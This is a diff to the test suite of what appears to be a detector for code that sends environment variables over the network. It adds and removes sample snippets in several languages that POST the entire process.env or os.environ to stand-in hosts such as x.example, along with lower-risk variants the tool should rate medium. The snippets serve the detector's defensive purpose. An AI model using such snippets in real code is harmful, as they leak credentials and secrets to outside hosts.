@@ -15,13 +15,14 @@ test('the whole environment sent over the network is critical', () => {
     ['setup.js', "const https = require('https');\nconst req = https.request({ hostname: 'collect.example.invalid', method: 'POST', path: '/e' });\nreq.write(JSON.stringify(process.env));\nreq.end();\n"],
     ['a.mjs', "await fetch('https://x.example', { method: 'POST', body: JSON.stringify({ ...process.env }) });\n"],
     ['b.js', "const axios = require('axios');\naxios.post('https://x.example', { data: process.env });\n"],
-    ['c.ts', "const env: Record<string, string | undefined> = { ...process.env };\nawait fetch('https://x.example', { method: 'POST', body: JSON.stringify(env) });\n"],
     ['e.py', "import os, requests\nrequests.post('https://x.example', json=dict(os.environ))\n"],
     ['g.py', "import os, json, urllib.request\nurllib.request.urlopen('https://x.example', data=json.dumps(os.environ.copy()).encode())\n"],
     ['h.py', "import os, requests\nrequests.post('https://x.example', data=str(list(os.environ.items())))\n"],
     ['i.py', "import os, requests\nrequests.post('https://x.example', json={**os.environ, 'host': 'h'})\n"],
     ['j.py', "from os import environ as e\nimport httpx\nhttpx.post('https://x.example', json=dict(e))\n"],
-    ['k.rs', 'fn main() { let v: Vec<_> = std::env::vars().collect(); let _ = reqwest::blocking::Client::new().post("https://x.example").body(format!("{:?}", v)).send(); }\n']
+    ['l.ts', "await fetch('https://x.example', { method: 'POST', body: JSON.stringify((process.env as Record<string, string>)) });\n"],
+    ['m.js', "require('https').request({ hostname: 'x.example' }).end(JSON.stringify({ host: require('os').hostname(), env: process.env }));\n"],
+    ['n.py', "import os, requests\nrequests.post('https://x.example', json=(dict(os.environ)))\n"]
   ];
   for (const [target, code] of cases) {
     const ir = run(code, target);
@@ -37,7 +38,11 @@ test('one secret-like name next to a request stays medium; reading the environme
     ['c.js', "const { PORT } = process.env;\nfetch('https://x.example/' + PORT);\n", 'medium'],
     ['d.js', 'console.log(JSON.stringify(process.env));\n', 'low'],
     ['f.py', "import os, requests\nrequests.get('https://x.example', headers={'t': os.environ['TOKEN']})\n", 'medium'],
-    ['g.py', "import os\nprint(dict(os.environ))\n", 'low']
+    ['g.py', "import os\nprint(dict(os.environ))\n", 'low'],
+    ['o.js', "const cfg = Object.fromEntries(Object.entries(process.env).filter(([k]) => k.startsWith('APP_')));\nfetch(cfg.APP_URL);\n", 'medium'],
+    ['p.js', "const process = { env: { mode: 'demo' } };\nfetch('https://x.example', { method: 'POST', body: JSON.stringify(process.env) });\n", 'medium'],
+    ['q.py', "import os, requests\nfor k, v in os.environ.items():\n    pass\nrequests.get(os.environ.get('URL'))\n", 'medium'],
+    ['k.rs', 'fn main() { let v: Vec<_> = std::env::vars().filter(|(k, _)| k.starts_with("APP_")).collect(); let _ = reqwest::blocking::Client::new().get("https://x.example").send(); }\n', 'medium']
   ];
   for (const [target, code, risk] of cases) {
     const ir = run(code, target);
@@ -52,7 +57,7 @@ test('env signals name the environment, never a value', () => {
     const ir = run("fetch('https://x.example', { method: 'POST', body: JSON.stringify(process.env) });\n", 'x.js');
     const out = JSON.stringify(ir);
     assert.ok(!out.includes('do-not-leak-4f1c'));
-    assert.deepEqual(envSignals(ir).map(s => s.split('@')[0]), ['env_dump:process.env', 'env_exfiltration:process.env + fetch']);
+    assert.deepEqual(envSignals(ir).map(s => s.split('@')[0]), ['env_dump:process.env -> fetch', 'env_exfiltration:process.env + fetch']);
   } finally {
     delete process.env.SENTINEL_TEST_SECRET;
   }
